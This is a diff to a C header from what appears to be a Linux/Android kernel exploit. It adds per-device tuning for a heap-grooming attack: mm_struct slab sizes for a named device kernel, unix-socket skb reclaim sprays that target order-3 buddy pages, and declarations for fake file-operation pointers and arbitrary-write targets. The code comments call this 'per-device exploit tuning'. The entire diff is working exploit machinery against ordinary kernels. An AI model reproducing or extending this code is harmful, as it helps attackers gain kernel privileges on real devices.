@@ -49,6 +49,9 @@
 #define __ASHMEMIOC 0x77
 #define ASHMEM_SET_NAME _IOW(__ASHMEMIOC, 1, char[ASHMEM_NAME_LEN])
 
+/* mm_struct slab object size (6.12 default 0x500). Devices with a different
+ * slab layout override it in devices/<name>/offsets.h (mm_struct_sz); e.g.
+ * yunluo 5.10.198 uses 0x3c0 (order-3 slab, 34 objects/slab). */
 #define MM_STRUCT_SZ 0x500
 #define MM_ORDER 3
 #define MM_PARTIALS 5
@@ -58,7 +61,23 @@
 #define ORDER3_SIZE (PAGE_SIZE << MM_ORDER)
 #define PIPE_CANDIDATE_PAGES 8
 #define SKB_SEND_SIZE (ORDER3_SIZE * 2)
+/* Default reclaim tuning (upstream behaviour: one 1 MiB socketpair, 4 sends).
+ * Devices can override each of these per-kernel in devices/<name>/offsets.h;
+ * a zero field there means "use the default below".
+ *  - skb_reclaim_sends: 64KB unix stream segments sent per reclaim socket
+ *    (each segment allocates two order-3 skb frag pages)
+ *  - skb_warmup_segs: segments sent/drained before the base slab is freed
+ *  - reclaim_sockets: socketpairs used for the reclaim spray
+ *  - reclaim_sndbuf: SO_SNDBUF per reclaim socket
+ *  - tail_pages: extra mm_struct slab pages kept full right after the base
+ *    slab so buddy_merge_likely() does not queue the freed base slab at the
+ *    order-3 free-list tail */
 #define SKB_RECLAIM_SENDS 4
+#define SKB_WARMUP_SEGS_DEFAULT 0
+#define RECLAIM_SOCKETS_DEFAULT 1
+#define RECLAIM_SNDBUF_DEFAULT (1 << 20)
+#define TAIL_PAGES_DEFAULT 0
+#define RECLAIM_SOCKETS_MAX 32
 #define FOPS_TABLE_OFF FOPS_OFF
 #define SKB_FRAG_BIAS 0
 
@@ -233,6 +252,7 @@ extern uintptr_t fake_left;
 extern uintptr_t fake_fops;
 extern uintptr_t binwrite_target;
 extern int pselect_custom_write;
+extern volatile int pselect_last_route_signal;
 extern uintptr_t pselect_custom_target;
 extern uintptr_t pselect_custom_value;
 
@@ -410,6 +430,16 @@ pid_t clone_leak_child(void);
 int open_memfd(pid_t child);
 void kill_child(pid_t child);
 void close_reclaim_sockets(void);
+void release_flood_pages(void);
+
+/* Per-device exploit tuning (from active_offsets; 0 = default above). */
+uint32_t cfg_mm_struct_sz(void);
+uint32_t cfg_ksnitch_collisions(void);
+uint32_t cfg_skb_reclaim_sends(void);
+uint32_t cfg_skb_warmup_segs(void);
+uint32_t cfg_reclaim_sockets(void);
+uint32_t cfg_reclaim_sndbuf(void);
+uint32_t cfg_tail_pages(void);
 void setup_kernelsnitch(void);
 int kernelsnitch_collision_count(void);
 int kernelsnitch_collisions_ready(void);
